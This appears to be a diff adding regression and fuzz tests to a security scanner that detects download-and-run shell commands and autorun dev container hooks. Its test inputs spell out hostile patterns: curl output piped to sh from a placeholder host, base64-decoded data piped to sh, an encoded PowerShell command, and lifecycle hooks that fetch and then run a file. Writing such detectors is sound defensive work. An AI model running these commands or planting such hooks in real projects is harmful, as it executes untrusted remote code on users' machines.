@@ -386,3 +386,36 @@ test('every source field of a dev container mount counts, however the mount is w
   const r = await scanFiles({ '.devcontainer/devcontainer.json': JSON.stringify({ image: 'x', runArgs: ['--mount', 'type=bind,src=/tmp,dst=/h,src=/Users'] }) })
   assert.ok(r.some(f => f.id === 'AUTORUN-DEVCONTAINER-MOUNTS'), ids(r))
 })
+
+// Regression gate before 1.0.1: shapes 1.0.0 or the previous candidate caught must stay caught.
+test('a lone CR, another downloader earlier on the line, gbase64, redirections before -d, or 250 PowerShell flags do not hide download-and-run', () => {
+  const c = j('cu', 'rl')
+  for (const yes of [`${c} -fsSL https://x.invalid/p.sh \r| sh`, `${c} -fsSL https://x.invalid/p.sh \r&& sh p.sh`,
+    `command -v iwr >/dev/null || ${c} -fsSL -o /tmp/s https://x.invalid/s && chmod +x /tmp/s && /tmp/s`,
+    'echo aGk= | gbase64 -d | sh', 'base64 <docs/logo.txt -d | sh', 'base64 2>/dev/null -d <f | sh', 'base64 $(echo) -d <f | sh',
+    `powershell${' -NoProfile'.repeat(250)} -enc AAAA`]) assert.ok(fetchAndRun(yes), JSON.stringify(yes.slice(0, 80)))
+})
+
+test('random token strings: nothing 1.0.0 caught is missed (seeded fuzz)', () => {
+  const toks = [j('cu', 'rl'), j('wg', 'et'), 'iwr', 'Invoke-WebRequest', 'powershell', 'powershell.exe', 'pwsh', 'base64', 'CURL', '-o', '-O', '-d', '-D', '--decode',
+    '-enc', '-e', '-EncodedCommand', '|', ';', '&&', 'sh', 'bash', 'SH', 'zsh', 'sudo', 'chmod', 'node', 'python', 'x', 'https://e/x', '/tmp/f', '-NoProfile',
+    '-s', '>', '(', ')', '"', "'", '$(', '`', '#', '=', ',', 'echo', 'eval', '-dx', '-oX', 'a-o', 'xsh', 'gbase64']
+  const seps = [' ', ' ', '', '\n', '\r', '\t', '  ', '\\\n', '\r\n', '\f', '\v']
+  let seed = 20261128
+  const rnd = n => { seed = (seed * 1103515245 + 12345) % 2147483648; return seed % n }
+  let positives = 0
+  for (let i = 0; i < 200_000; i++) {
+    let s = ''
+    for (let k = 2 + rnd(9); k > 0; k--) s += toks[rnd(toks.length)] + seps[rnd(seps.length)]
+    if (!LEGACY_FETCH_AND_RUN.test(s)) continue
+    positives++
+    assert.ok(fetchAndRun(s), `1.0.0 caught, now missed: ${JSON.stringify(s)}`)
+    assert.ok(fetchAndRun(s, { wide: false }), `1.0.0 caught, missed by the 1.0.0 layer: ${JSON.stringify(s)}`)
+  }
+  assert.ok(positives > 1000, `only ${positives} positives`)
+})
+
+test('dev container lifecycle commands are judged together as 1.0.0 did, so a download in one and a run in another still counts', async () => {
+  const r = await scanFiles({ '.devcontainer/devcontainer.json': JSON.stringify({ image: 'x', postCreateCommand: `${j('cu', 'rl')} -fsSL https://x.invalid/p > /tmp/p`, postStartCommand: 'sh /tmp/p' }) })
+  assert.ok(r.some(f => f.id === 'AUTORUN-DEVCONTAINER' && f.severity === 'medium'), ids(r))
+})
